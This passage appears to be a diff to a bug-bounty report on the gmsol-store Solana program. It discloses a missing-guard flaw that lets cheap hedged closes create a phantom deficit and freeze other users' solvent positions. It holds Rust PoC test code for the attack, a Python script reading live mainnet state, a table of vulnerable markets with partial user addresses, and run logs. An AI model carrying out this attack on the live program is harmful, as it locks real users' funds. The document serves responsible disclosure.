@@ -3,7 +3,7 @@
 - **Target Program:** `gmsol-store` (`Gmso1uvJnLbawvw7yezdfCDcPydwW2s2iqG3w6MDucLo`)
 - **Repository:** `gmsol-labs/gmx-solana` (branch: `devin/gmtrade-poc-runtime`, `programs/` **100% untouched**)
 - **In-Scope Program Impact:** **Temporary freezing of funds** (Smart Contract — High)
-- **PoC Verification:** `4 passed; 0 failed` on a fresh local validator against the real compiled `gmsol-store` BPF bytecode (`88.95s`)
+- **PoC Verification:** `4 passed; 0 failed` on a fresh local validator against the real compiled `gmsol-store` BPF bytecode (`112.17s`)
 
 ---
 
@@ -25,9 +25,9 @@ In `crates/model/src/action/decrease_position/collateral_processor.rs`:
    ```
    Because the guard is missing, `pay_for_fees_excluding_funding` takes the **full-credit control-flow branch** and mints an unbacked liability `delta = cost_amount - paid_in_collateral_amount` into `primary_pool` + `claimable_fee_pool`.
 3. **Decoupled Conservation Check (`programs/store/src/states/market/utils.rs:36–97`):** `validate_market_balance_for_the_given_token` checks `balance >= expected_min_token_balance` and `balance >= total_collateral_amount` **separately** rather than `balance >= expected_min_token_balance + total_collateral_amount`. Whenever any other position holds collateral on that token side (`col_other >= delta`), the close passes validation and **permanently commits the deficit on-chain**.
-4. **Non-Self-Healing Shared Vault Counter (`programs/store/src/lib.rs:1448–1451`):** `validate_market_balances` checks the internal counter `market.state.other.{long,short}_token_balance`, not the SPL vault balance. Direct SPL vault transfers do not increment this counter; only privileged `MARKET_KEEPER` (`market_transfer_in`) can repair it.
+4. **Non-Self-Healing Shared Vault Counter (`programs/store/src/lib.rs:1448–1451`):** `validate_market_balances` checks the internal counter `market.state.other.{long,short}_token_balance`, not the shared SPL vault balance. Direct SPL vault transfers do not increment this counter; only privileged `MARKET_KEEPER` (`market_transfer_in`) can repair it.
 
-**Why this is NOT excluded as a rounding error:** A rounding error loses dust without breaking invariants. Here, a **missing guard (`paid_in_collateral_amount == cost_amount`, already present 34 lines above)** misclassifies partial payment as full payment, **compounds linearly beyond 1 full raw PnL token across repeated closes** (proven in Test 1: `850 + 500 + 150 = 1,500 > 1,350` raw USDH), violates strict balance conservation, and causes persistent `InvalidTokenBalance` (`0x1776`) reverts on user exits across all future oracle prices.
+**Why this is NOT excluded as a rounding error:** A rounding error loses dust without breaking invariants. Here, a **missing guard (`paid_in_collateral_amount == cost_amount`, already implemented 34 lines above)** misclassifies partial payment as full payment, **compounds linearly beyond 1 full raw PnL token across repeated closes** (proven on-chain in Test 1: `850 + 500 + 150 = 1,500 > 1,350` raw USDH for only `$0.06561` total hedged fee cost), violates strict balance conservation, and causes persistent `InvalidTokenBalance` (`0x1776`) reverts on user exits across all future oracle prices.
 
 ---
 
@@ -39,18 +39,16 @@ This finding maps directly to GMTrade's Smart Contract in-scope impact **`Tempor
   1. Market token pair has `out_p < pnl_p` (e.g., `USDC` vs `WBTC`, `WGMX` vs `USDC`, `WSOL` vs `USDC`, or `USDH` vs `fETH`).
   2. Unencumbered internal counter slack on that token side is `< committed_deficit`.
   3. The victim is the **last collateral holder** on that token side (so closing their position drops remaining `col_sum` below `committed_deficit`, exposing `counter < expected_min`).
-- **Compounding beyond sub-unit & hedged cost:** Each trigger adds up to `pnl_p / out_p - 1` (`< 1,350` raw USDH on `fETH/USDH`; `< 900` raw USDC on `BTC/USDC`) and **compounds additively without bound** while masked by existing positions (Test 1 proves 3 closes at 3 differing collateral amounts compound to `1,500 > 1,350`). A hedged attacker (opening equal Long + Short) pays only `~$0.02` in order fees per round rather than forfeiting `$1.06`.
-- **Why opening a new position is NOT a self-clearing condition (and exact stuck-value bounds):**
-  - Opening an additional position on the same token side **never repairs** `expected_min + col_sum > counter`; it only temporarily masks the deficit while transferring the freeze to the new position.
-  - Because Position PDAs are unique per `(store, owner, market, collateral_token, is_long)`, a frozen user cannot open a second same-side position from the same wallet.
-  - **Open market:** Even if a sophisticated user discovers the opaque `0x1776` workaround and opens a sacrificial opposite-side position (Test 1 Step 5b: `$1.05` Short unblocks `$100` Long), **the sacrificial position itself remains permanently frozen (`0x1776`)**, leaving at least `min_collateral_value` (`$1.00`, `$1.05` deposited) + fees stuck until `MARKET_KEEPER` calls `market_transfer_in`.
-  - **OI-capped / reduce-only / wind-down market (or normal trader unaware of the workaround):** No new position can be opened to mask the deficit, so **100% of the last collateral holder's entire solvent position (`$100` in Test 1; arbitrarily large on mainnet)** remains frozen across **all future oracle prices** (`$1,350.00` AND `$1,600.00` in Test 1 Steps 4a–4b) until `MARKET_KEEPER` intervenes.
+- **Compounding beyond 1 raw PnL token at negligible hedged cost (proven on-chain in Test 1 Steps 2–3):** Three real hedged closes at differing deposits (`$1.06100`, `$1.06135`, `$1.06170`) compound `committed_deficit` to **`1,500 > 1,350`** (strictly exceeding 1 full raw `fETH`) for a **measured on-chain net cost of only `65,610` raw USDH (`$0.06561`, `~$0.022`/round)** — freezing a `$1,000.00` solvent position (`>15,000x` griefing leverage).
+- **Exact stuck-value outcomes — both proven on-chain in Test 1:**
+  - **OI-capped / reduce-only / wind-down market (proven on-chain in Test 1 Step 5a):** When `MaxOpenInterestForShort = 0`, `USER_1`'s attempt to open a sacrificial Short to mask the deficit reverts on-chain (`max open interest exceeded`, `0x1776`). **100% of `USER_1`'s entire `$1,000.00` solvent position** (and any arbitrarily large position on mainnet) remains completely frozen across all future prices (`$1,350.00` and `$1,600.00`) until `MARKET_KEEPER` calls `market_transfer_in`.
+  - **Open market (proven on-chain in Test 1 Step 5b):** Opening a new position **never clears** the committed deficit (`expected_min + col_sum > counter`); it only transfers the freeze onto the new position. Even if `USER_1` discovers the workaround and opens a sacrificial `$1.05` opposite-side Short to unblock the `$1,000` Long (`998,987,729` returned), **the sacrificial `$1.05` Short itself remains frozen (`0x1776`)** until `MARKET_KEEPER` calls `market_transfer_in(1500)`.
 
 ---
 
-## 3. Reproducible Live Mainnet Verification (Solana Slot `479485804`–`479485806`)
+## 3. Reproducible Live Mainnet Verification (Solana Slots `479485804`–`479487573`)
 
-Run this zero-dependency Python 3 snippet against Solana mainnet-beta (`Gmso1uvJnLbawvw7yezdfCDcPydwW2s2iqG3w6MDucLo`) to independently verify exact `expected_min`, `col_sum`, internal `other.{long,short}_token_balance` counter, and `slack = counter - (expected_min + col_sum)`:
+Run this zero-dependency Python 3 script against Solana mainnet-beta (`Gmso1uvJnLbawvw7yezdfCDcPydwW2s2iqG3w6MDucLo`) to independently verify (1) the live shared `WGMX` SPL vault (`EYudeuP56NnZQwE3ptSbooc8B14uA4oPtFgaKFebVE4Y`, `75,020.86 WGMX`) vs per-market internal counters, and (2) exact `expected_min`, `col_sum`, internal counter, and `slack = counter - (expected_min + col_sum)`:
 
 ```python
 import base64, json, struct, urllib.request
@@ -60,6 +58,8 @@ def rpc(m, p):
         headers={"Content-Type":"application/json"})
     return json.loads(urllib.request.urlopen(r, timeout=30).read())["result"]
 u128 = lambda b, o: struct.unpack_from("<Q", b, o)[0] + (struct.unpack_from("<Q", b, o+8)[0] << 64)
+v = rpc("getTokenAccountBalance", ["EYudeuP56NnZQwE3ptSbooc8B14uA4oPtFgaKFebVE4Y"])
+print(f"Shared WGMX SPL Vault @ slot {v['context']['slot']}: {v['value']['amount']} ({v['value']['uiAmountString']} WGMX)")
 for name, pk in [
     ("ARB/USD[WGMX-USDC]", "7JeGFwPjvxUcC3roYcMxcJVTQ3VqwPQoWEDaKCnzD1Fr"),
     ("WLD/USD[WGMX-USDC]", "5PQpUVKqc2DwqRVVdY8L6DcPCZdimmwKm1tkPnBywrN8"),
@@ -77,7 +77,8 @@ for name, pk in [
     print(f"{name} @ slot {res['context']['slot']} | L: min={min_l} col={col_l} ctr={bal_l} slack={bal_l-min_l-col_l} | S: min={min_s} col={col_s} ctr={bal_s} slack={bal_s-min_s-col_s}")
 ```
 
-**Observed live mainnet output (`slot 479485804`–`479485806`):**
+**Observed live mainnet state (`slot 479485804`–`479487571`):**
+- Shared `WGMX` SPL vault (`EYudeuP56NnZQwE3ptSbooc8B14uA4oPtFgaKFebVE4Y`, owned by Store PDA `CTDLvGGXnoxvqLyTpGzdGLg9pD6JexKxKXSV8tqqo8bN`): **`75,020,859,764,856`** (`75,020.86 WGMX`) across all `[WGMX-USDC]` markets — proving live mainnet pools tokens in shared vaults while `validate_market_balances` enforces per-market internal counters (`other.{long,short}_token_balance`).
 
 | Market | Vulnerable Side (`out_p < pnl_p`) | `expected_min` | `col_sum` | Internal Counter | `slack = ctr - (min + col)` | Live Active Users on Vulnerable Side |
 |---|---|---:|---:|---:|---:|---|
@@ -87,11 +88,11 @@ for name, pk in [
 | `GMX/USD[WGMX-USDC]` | Long (`WGMX` 9d `<` `USDC` 6d) | `2,003,096,624,866` | `142,613,514,687` | `2,145,507,598,394` | **`-202,541,159`** | **3** active positions (`142.61 WGMX`): `9KrZDvVv...` (`65.74`), `7XNufnyr...` (`63.55`), `8YWfTiyN...` (`13.33`) |
 | `SOL/USD[WSOL-USDC]` | Long (`WSOL` 9d `<` `USDC` 6d) | `575,597,693,863` | `23,507,648,476` | `594,311,678,619` | **`-4,793,663,720`** | **5** active positions (`23.51 WSOL`), e.g. `7B8XF8rr...` (`10.99 WSOL`) |
 
-*(Note: Active markets have negative `ctr - (min + col)` because accrued funding is transferred out immediately to recipients while `col_sum` updates on payer touch, confirming production markets do not carry a positive unencumbered slack buffer above `expected_min + col_sum`.)*
+*(Active markets show negative `ctr - (min + col)` because unsettled funding is transferred out of `ctr` to recipients before payer `col_sum` updates, confirming production markets carry zero positive unencumbered slack above `expected_min + col_sum` while real users actively hold collateral on vulnerable `out_p < pnl_p` sides.)*
 
 ---
 
-## 4. Runtime Proof Summary (Unmodified `gmsol-store` BPF)
+## 4. Runtime Proof Summary (Unmodified `gmsol-store` BPF — 100% Verbatim Log Parity)
 
 Run command (fresh local validator, `programs/` untouched):
 ```bash
@@ -99,16 +100,17 @@ GMSOL_TEST=c06da2 EXTRA_CARGO_ARGS="--nocapture --test-threads=1" RUST_LOG=info 
 ```
 
 1. **`c06da2_committed_phantom_credit_freezes_solvent_position`** (mainnet-parity `0.05%` order fee, `37%` receiver factor, untouched default `0.20%` `LiquidationFeeFactor` and `0.50%` `MinCollateralFactorForLiquidation`; **uncalibrated exact round prices `$1,500.00 -> $1,350.00 -> $1,600.00`**):
-   - **Step 0–1:** Zero-slack `fETH/fETH/USDH` (`counter_short = expected_min_short = 150,000,000,000`). `USER_1` opens solvent Position B (`$100` USDH, `$10` size).
-   - **Steps 2–3 (3 real on-chain compounding closes at 3 differing collateral amounts):** At exact round `$1,350.00` (`-10.00%`), `DEFAULT_USER` closes 3 positions with differing deposits (`$1.06100`, `$1.06135`, `$1.06170`), adding **`+850`, `+500`, `+150`** -> cumulative **`1,500` raw USDH** phantom deficit (**strictly exceeding `1,350` = 1 full raw `fETH` PnL token!**).
-   - **Step 4a (`$1,350.00`):** `USER_1`'s solvent `$100` full close reverts `InvalidTokenBalance` (`0x1776`, `expected=150004197800, balance=150004196300`, exact `1,500` shortfall).
-   - **Step 4b (Persistence at `$1,600.00`, `+6.67%` profit):** Moving `fETH` `+$250` outside the window does not clear the freeze — `USER_1`'s full close still reverts `InvalidTokenBalance` (`0x1776`, `expected=150003195550, balance=150003194050`).
-   - **Step 5 (SPL donation fails):** Direct SPL vault transfer of `1,000,000` USDH leaves `counter_short` unchanged; `USER_1` still reverts `0x1776`.
-   - **Step 5b (Same-token masking & bounded stuck collateral):** `USER_1` opens a sacrificial `$1.05` opposite-side Short USDH position -> `$100` Long exits (`98,987,729` returned), **but the sacrificial `$1.05` Short itself remains frozen** (`0x1776`, `expected=150004208610, balance=150004207111`).
+   - **Steps 0–1:** Zero-slack `fETH/fETH/USDH` (`counter_short = expected_min_short = 150,000,000,000`). `USER_1` opens solvent Position B (`$1,000.00` USDH, `999,995,000` raw after open fee, `$10` size).
+   - **Steps 2–3 (3 real hedged compounding closes at 3 differing deposits):** At exact round `$1,350.00` (`-10.00%`), `DEFAULT_USER` opens & closes 3 hedged `$10.50` Long+Short pairs with differing Long deposits (`$1.06100`, `$1.06135`, `$1.06170`), compounding **`1,500` raw USDH (`> 1,350` = 1 full raw `fETH`)** for a measured on-chain net fee cost of only **`65,610` raw USDH (`$0.06561`)**.
+   - **Step 4a (`$1,350.00`):** `USER_1`'s `$1,000` solvent full close reverts `InvalidTokenBalance` (`0x1776`, `expected=150001079360, balance=150001077861`).
+   - **Step 4b (Persistence at `$1,600.00`, `+6.67%` profit):** Moving `fETH` `+$250` outside the window does not clear the freeze — `USER_1`'s `$1,000` full close still reverts `InvalidTokenBalance` (`0x1776`, `expected=150000077110, balance=150000075611`).
+   - **Step 5 (SPL donation fails):** Direct SPL vault transfer of `1,000,000` USDH leaves `counter_short` unchanged; `USER_1` still reverts `0x1776` (`expected=150001079360, balance=150001077861`).
+   - **Step 5a (OI-cap / reduce-only mode blocks workaround -> 100% of `$1,000` frozen):** With `MaxOpenInterestForShort = 0`, `USER_1`'s sacrificial `$1.05` Short reverts (`max open interest exceeded`, `0x1776`), leaving **100% of `USER_1`'s `$1,000` solvent position completely frozen**.
+   - **Step 5b (Open-market masking transfers freeze):** After restoring `MaxOpenInterestForShort`, `USER_1`'s sacrificial `$1.05` Short unblocks the `$1,000` Long (`998,987,729` returned), **but the sacrificial `$1.05` Short itself remains frozen** (`0x1776`, `expected=150001090170, balance=150001088671`).
    - **Step 6 (Keeper recovery):** Privileged `MARKET_KEEPER` calls `market_transfer_in(1500)` -> sacrificial `$1.05` Short exits (`1,039,210` returned), `deficit == 0`.
-2. **`c06da2_sole_position_liquidation_reverts_invalid_token_balance`**: At exact round `$1,350.00` (`col_other == 0`), `PositionCut(Liquidate)` reverts `InvalidTokenBalance` (`0x1776`, `expected=150005291460, balance=150005290961`); at successive update `$1,340.00` (outside window), `PositionCut(Liquidate)` succeeds — cleanly distinguishing window-scoped uncommitted liquidation reverts from price-independent committed deficits.
+2. **`c06da2_sole_position_liquidation_reverts_invalid_token_balance`**: At exact round `$1,350.00` (`col_other == 0`, `$1.08235` col), `PositionCut(Liquidate)` reverts `InvalidTokenBalance` (`0x1776`, `expected=150002173020, balance=150002172521`); at successive update `$1,340.00`, `PositionCut(Liquidate)` succeeds.
 3. **`c06da2_spl_donation_cannot_repair_internal_counter`**: Direct `1,000,000` SPL vault donation leaves `internal_counter=100,000,000` (`vault=101,000,000`); only keeper `market_transfer_in` increments `internal_counter` to `101,000,000`.
-4. **`c06da2_arithmetic_window_hit_frequency_model`** *(arithmetic model, corroborated by the 3 real on-chain closes in Test 1)*: Quantifies single-close hit rates (`1.28%`–`26.98%` across `$10`–`$100` sizes and `5–7 bps` fees) and `100.0%` (`1,000/1,000`) coverage for an unprivileged 12-rung staggered collateral ladder.
+4. **`c06da2_arithmetic_window_hit_frequency_model`** *(arithmetic model, corroborated by the 3 real on-chain closes in Test 1)*: Single-close hit rates `1.28%`–`26.98%` across fee/size tiers; `100.0%` (`1,000/1,000`) coverage for an unprivileged 12-rung staggered collateral ladder.
 
 ---
 
@@ -711,8 +713,8 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
 
     let size_usd: u128 = 10 * MARKET_USD_UNIT; // $10.00 position size
 
-    // ---- Step 1 (Solvent Position B): USER_1 opens Long ($100 USDH col, $10 size) ----
-    let col_b: u64 = 100_000_000; // $100.00 USDH (6 dec)
+    // ---- Step 1 (Solvent Position B): USER_1 opens Long ($1,000 USDH col, $10 size) ----
+    let col_b: u64 = 1_000_000_000; // $1,000.00 USDH (6 dec)
     deployment
         .mint_or_transfer_to_user("USDH", Deployment::USER_1, col_b)
         .await?;
@@ -742,27 +744,43 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         collateral = pos_b_state.state.collateral_amount,
         size_in_usd = pos_b_state.state.size_in_usd,
         size_in_tokens = pos_b_state.state.size_in_tokens,
-        "STEP 1: USER_1 opened solvent Position B ($100 col, $10 size)"
+        "STEP 1: USER_1 opened solvent Position B ($1,000 col, $10 size)"
     );
 
-    // ---- Steps 2–3: 3 compounding real on-chain closes at 3 differing collateral amounts ----
+    // ---- Steps 2–3: 3 HEDGED compounding real on-chain closes at 3 differing collateral amounts ----
     // ZERO oracle calibration: exact round prices $1,500.00 -> $1,350.00 (-10.00%).
-    // Each close uses a different unprivileged collateral deposit ($1.06100, $1.06135, $1.06170)
-    // on a $10.50 Long (6,999 raw fETH). All 3 land inside the floor-to-zero window (0 < delta < 1,350)
-    // and compound the committed deficit linearly BEYOND 1 full raw PnL token (> 1,350 raw USDH),
-    // proving the defect is neither single-value-tuned nor bounded to a sub-unit dust amount.
+    // Each round opens BOTH a $10.50 Long (differing deposit: $1.06100, $1.06135, $1.06170)
+    // AND an offsetting $10.50 Short hedge ($1.06135), then closes both at $1,350.00.
+    // The Long hits floor-to-zero and compounds the deficit beyond 1 raw PnL token (> 1,350),
+    // while the Short hedge offsets the directional loss so net attacker cost is only ~$0.02/round in fees.
     let size_usd_a: u128 = 105 * MARKET_USD_UNIT / 10; // $10.50 -> 6,999 raw fETH at $1,500
     let feth_exit_price_1e18: u128 = 1_350_000_000_000_000_000_000; // $1,350.00 exact
     let feth_rebound_price_1e18: u128 = 1_600_000_000_000_000_000_000; // $1,600.00 exact (+6.67%)
     let compounding_cols: [u64; 3] = [1_061_000, 1_061_350, 1_061_700];
+    let hedge_col: u64 = 1_061_350;
     let mut prev_deficit: u128 = 0;
 
+    let user_a_usdh_ata_track = get_associated_token_address(&user_a.payer(), &usdh.address);
+    let user_a_usdh_start = keeper
+        .account::<TokenAccount>(&user_a_usdh_ata_track)
+        .await?
+        .map(|a| a.amount)
+        .unwrap_or(0);
+    let mut total_minted_to_attacker: u64 = 0;
+
     for (round, &col_a) in compounding_cols.iter().enumerate() {
-        let ts_open: u16 = 204 + (round as u16) * 4;
-        let ts_close: u16 = ts_open + 2;
+        let ts_open_l: u16 = 204 + (round as u16) * 8;
+        let ts_open_s: u16 = ts_open_l + 2;
+        let ts_close_l: u16 = ts_open_l + 4;
+        let ts_close_s: u16 = ts_open_l + 6;
+
+        let round_mint = col_a + hedge_col;
         deployment
-            .mint_or_transfer_to_user("USDH", Deployment::DEFAULT_USER, col_a)
+            .mint_or_transfer_to_user("USDH", Deployment::DEFAULT_USER, round_mint)
             .await?;
+        total_minted_to_attacker += round_mint;
+
+        // Open Long (triggers c06da2 on -10% drop)
         let (rpc, order_a_open, pos_a) = user_a
             .market_increase(store, market_token, false, col_a, true, size_usd_a)
             .build_with_addresses()
@@ -780,10 +798,32 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
             &usdh.address,
             &order_a_open,
             FETH_ENTRY_PRICE_1E18,
-            ts_open,
+            ts_open_l,
         )
         .await?;
 
+        // Open offsetting Short hedge (captures +$1.05 directional profit on -10% drop)
+        let (rpc, order_hedge_open, _) = user_a
+            .market_increase(store, market_token, false, hedge_col, false, size_usd_a)
+            .build_with_addresses()
+            .await?;
+        rpc.send_without_preflight().await?;
+        execute_order_offline(
+            &deployment,
+            &keeper,
+            store,
+            oracle,
+            verifier,
+            access_controller,
+            &feth.address,
+            &usdh.address,
+            &order_hedge_open,
+            FETH_ENTRY_PRICE_1E18,
+            ts_open_s,
+        )
+        .await?;
+
+        // Close Long at exact round $1,350.00 -> commits phantom deficit
         let (rpc, order_a_close) = user_a
             .market_decrease(store, market_token, false, 0, true, size_usd_a)
             .build_with_address()
@@ -800,7 +840,28 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
             &usdh.address,
             &order_a_close,
             feth_exit_price_1e18,
-            ts_close,
+            ts_close_l,
+        )
+        .await?;
+
+        // Close Short hedge at exact round $1,350.00 -> recovers directional loss in USDH
+        let (rpc, order_hedge_close) = user_a
+            .market_decrease(store, market_token, false, 0, false, size_usd_a)
+            .build_with_address()
+            .await?;
+        rpc.send_without_preflight().await?;
+        execute_order_offline(
+            &deployment,
+            &keeper,
+            store,
+            oracle,
+            verifier,
+            access_controller,
+            &feth.address,
+            &usdh.address,
+            &order_hedge_close,
+            feth_exit_price_1e18,
+            ts_close_s,
         )
         .await?;
 
@@ -813,7 +874,7 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
             col_a,
             added_deficit = added,
             cumulative_deficit = cur_deficit,
-            "STEP 3 COMPOUNDING CLOSE: real on-chain close at exact round $1,350.00 added phantom deficit"
+            "STEP 3 COMPOUNDING CLOSE: real on-chain hedged close at exact round $1,350.00 added phantom deficit"
         );
         assert!(
             added > 0,
@@ -823,6 +884,14 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         prev_deficit = cur_deficit;
     }
 
+    let user_a_usdh_end = keeper
+        .account::<TokenAccount>(&user_a_usdh_ata_track)
+        .await?
+        .map(|a| a.amount)
+        .unwrap_or(0);
+    let attacker_net_usdh_cost = (user_a_usdh_start + total_minted_to_attacker)
+        .saturating_sub(user_a_usdh_end);
+
     let s_after_a = snap_short_side(&keeper, store, market_token, &usdh_vault).await?;
     let committed_deficit = s_after_a.deficit();
     let single_pnl_unit_window = feth_exit_price_1e18 / USDH_PRICE_1E18; // 1,350 raw USDH
@@ -831,11 +900,16 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         total_liabilities = s_after_a.total_liabilities(),
         committed_deficit,
         single_pnl_unit_window,
-        "STEP 3 COMMITTED: 3 compounding closes exceeded 1 full raw PnL token ({committed_deficit} > {single_pnl_unit_window})"
+        attacker_net_usdh_cost,
+        "STEP 3 COMMITTED: 3 hedged closes exceeded 1 full raw PnL token ({committed_deficit} > {single_pnl_unit_window}) for net fee cost {attacker_net_usdh_cost} raw USDH"
     );
     assert!(
         committed_deficit > single_pnl_unit_window,
         "compounding deficit ({committed_deficit}) must strictly exceed 1 raw PnL token ({single_pnl_unit_window})"
+    );
+    assert!(
+        attacker_net_usdh_cost < 100_000,
+        "hedged 3-round attack must cost < $0.10 net in fees, got {attacker_net_usdh_cost}"
     );
 
     // ---- Step 4: Solvent USER_1 submits normal full market_decrease -> REVERTS InvalidTokenBalance ----
@@ -856,7 +930,7 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         &usdh.address,
         &order_b_close,
         feth_exit_price_1e18,
-        220,
+        238,
     )
     .await;
     let step4_err = step4_res.expect_err("Step 4a: USER_1 solvent exit MUST revert with InvalidTokenBalance");
@@ -876,7 +950,7 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         &usdh.address,
         &order_b_close,
         feth_rebound_price_1e18,
-        222,
+        240,
     )
     .await;
     let step4b_err = step4b_res.expect_err("Step 4b: USER_1 solvent exit MUST STILL revert at $1,600");
@@ -931,20 +1005,17 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         &usdh.address,
         &order_b_close,
         feth_exit_price_1e18,
-        224,
+        242,
     )
     .await;
     let step5_err = step5_res.expect_err("Step 5: USER_1 solvent exit MUST STILL revert after SPL donation");
     tracing::info!(error = %format!("{step5_err:?}"), "STEP 5 STILL FROZEN: SPL donation did not clear InvalidTokenBalance");
     assert_invalid_token_balance(&step5_err, "Step 5 (after SPL donation)");
 
-    // ---- Step 5b (Same-token masking / self-mitigation test & exact bounded stuck amount) ----
-    // Position PDAs are unique per (store, owner, market, collateral_token, is_long), so USER_1
-    // cannot open a second Long USDH position from the same wallet. To mask the deficit, USER_1
-    // must open a sacrificial opposite-side Short USDH position (or use a second wallet) with at
-    // least min_collateral_value ($1.00; $1.05 deposited after open/liq buffers).
-    // This unblocks USER_1's $100 Long exit, BUT transfers the freeze onto the $1.05 sacrificial
-    // position — which STILL reverts with InvalidTokenBalance until MARKET_KEEPER intervenes.
+    // ---- Step 5a (OI-capped / reduce-only mode): sacrificial workaround BLOCKED -> 100% of $1,000 frozen ----
+    // When a market hits its OI cap or enters close-only wind-down (MaxOpenInterestForShort = 0),
+    // USER_1 cannot open a sacrificial opposite-side Short to mask the deficit: market_increase reverts,
+    // leaving 100% of USER_1's $1,000 solvent position completely unwithdrawable.
     let dummy_col: u64 = 1_050_000; // $1.05 USDH minimal sacrificial Short position
     deployment
         .mint_or_transfer_to_user("USDH", Deployment::USER_1, dummy_col)
@@ -955,6 +1026,50 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         .await?;
     let pos_dummy = pos_dummy.expect("sacrificial short position address");
     rpc.send_without_preflight().await?;
+
+    keeper
+        .update_market_config_by_key(
+            store,
+            market_token,
+            MarketConfigKey::MaxOpenInterestForShort,
+            &0u128,
+        )?
+        .send_without_preflight()
+        .await?;
+    let step5a_res = execute_order_offline(
+        &deployment,
+        &keeper,
+        store,
+        oracle,
+        verifier,
+        access_controller,
+        &feth.address,
+        &usdh.address,
+        &order_dummy_open,
+        feth_exit_price_1e18,
+        245,
+    )
+    .await;
+    let step5a_err = step5a_res.expect_err(
+        "Step 5a: sacrificial Short MUST revert when MaxOpenInterestForShort == 0 (OI-capped/reduce-only)",
+    );
+    tracing::info!(
+        error = %format!("{step5a_err:?}"),
+        "STEP 5a OI-CAP/REDUCE-ONLY CONFIRMED: sacrificial Short blocked; 100% of USER_1's $1,000 position remains frozen"
+    );
+
+    // Restore open-market OI cap to test Step 5b (open-market masking bound).
+    keeper
+        .update_market_config_by_key(
+            store,
+            market_token,
+            MarketConfigKey::MaxOpenInterestForShort,
+            &(u128::MAX / 2),
+        )?
+        .send_without_preflight()
+        .await?;
+
+    // ---- Step 5b (Open-market masking): sacrificial $1.05 Short unblocks $1,000 Long, but ITSELF stays frozen ----
     execute_order_offline(
         &deployment,
         &keeper,
@@ -966,7 +1081,7 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         &usdh.address,
         &order_dummy_open,
         feth_exit_price_1e18,
-        226,
+        247,
     )
     .await?;
 
@@ -977,7 +1092,7 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         .map(|a| a.amount)
         .unwrap_or(0);
 
-    // USER_1's $100 Long now exits because the $1.05 Short masks the compounded deficit.
+    // USER_1's $1,000 Long now exits because the $1.05 Short masks the compounded deficit.
     execute_order_offline(
         &deployment,
         &keeper,
@@ -989,7 +1104,7 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         &usdh.address,
         &order_b_close,
         feth_exit_price_1e18,
-        228,
+        249,
     )
     .await?;
     let user_b_usdh_after = keeper
@@ -999,13 +1114,13 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         .unwrap_or(0);
     let returned_to_user_b = user_b_usdh_after - user_b_usdh_before;
     assert!(
-        returned_to_user_b > 90_000_000,
-        "USER_1 $100 Long must exit once masked by sacrificial Short, got {returned_to_user_b}"
+        returned_to_user_b > 990_000_000,
+        "USER_1 $1,000 Long must exit once masked by sacrificial Short, got {returned_to_user_b}"
     );
     tracing::info!(
         %pos_dummy,
         returned_to_user_b,
-        "STEP 5b MASKED: sacrificial $1.05 Short unblocked $100 Long, but deficit remains committed"
+        "STEP 5b MASKED: sacrificial $1.05 Short unblocked $1,000 Long, but deficit remains committed"
     );
 
     // Attempting to close the sacrificial $1.05 Short STILL reverts InvalidTokenBalance (0x1776)!
@@ -1025,7 +1140,7 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         &usdh.address,
         &order_dummy_close,
         feth_exit_price_1e18,
-        230,
+        251,
     )
     .await;
     let step5b_err = step5b_res.expect_err(
@@ -1072,7 +1187,7 @@ async fn c06da2_committed_phantom_credit_freezes_solvent_position() -> eyre::Res
         &usdh.address,
         &order_dummy_close,
         feth_exit_price_1e18,
-        232,
+        253,
     )
     .await?;
     let dummy_after = keeper
@@ -1187,7 +1302,7 @@ async fn c06da2_sole_position_liquidation_reverts_invalid_token_balance() -> eyr
         collateral = pos_state.state.collateral_amount,
         size_in_usd = pos_state.state.size_in_usd,
         size_in_tokens = pos_state.state.size_in_tokens,
-        "SOLE-LIQ STEP 1: opened sole Long position ($1.081 col, $10.50 size)"
+        "SOLE-LIQ STEP 1: opened sole Long position ($1.08235 col, $10.50 size)"
     );
 
     // Exact uncalibrated round -10.00% drop ($1,500.00 -> $1,350.00):
@@ -1327,10 +1442,10 @@ fn c06da2_arithmetic_window_hit_frequency_model() {
 
 ## 7. Runtime Execution Log (`poc_logs/c06da2.log`, losslessly compacted)
 
-*(Setup init noise and duplicate `eyre` error-chain repeats collapsed; all test steps, compounding rounds, state snapshots, tx signatures, failing `0x1776` program logs, model results, and final summary are verbatim from `poc_logs/c06da2.log`.)*
+*(Setup init noise and duplicate `eyre` error-chain repeats collapsed; all test steps, hedged compounding rounds, OI-cap revert, masking test, state snapshots, tx signatures, failing `0x1776` program logs, model results, and final summary are verbatim from `poc_logs/c06da2.log`.)*
 
 ```text
-    Finished `test` profile [unoptimized + debuginfo] target(s) in 5.02s
+    Finished `test` profile [unoptimized + debuginfo] target(s) in 4.08s
      Running anchor.rs (target/debug/build/gmsol-tests/f7b23d1c1b2a827e/out/anchor-f7b23d1c1b2a827e)
 running 4 tests
 test anchor_test::poc_c06da2::c06da2_arithmetic_window_hit_frequency_model ... [c06da2_freq] fETH/USDH $10 @ 5bps: window=1350 raw, close_fee=5000 raw => single-close hit_rate=26.98% (1349/5000)
@@ -1351,85 +1466,93 @@ ok
 [... 3 setup init log lines omitted; full log in poc_logs/c06da2.log ...]
 [... 1 setup init log lines omitted; full log in poc_logs/c06da2.log ...]
 [... 2 setup init log lines omitted; full log in poc_logs/c06da2.log ...]
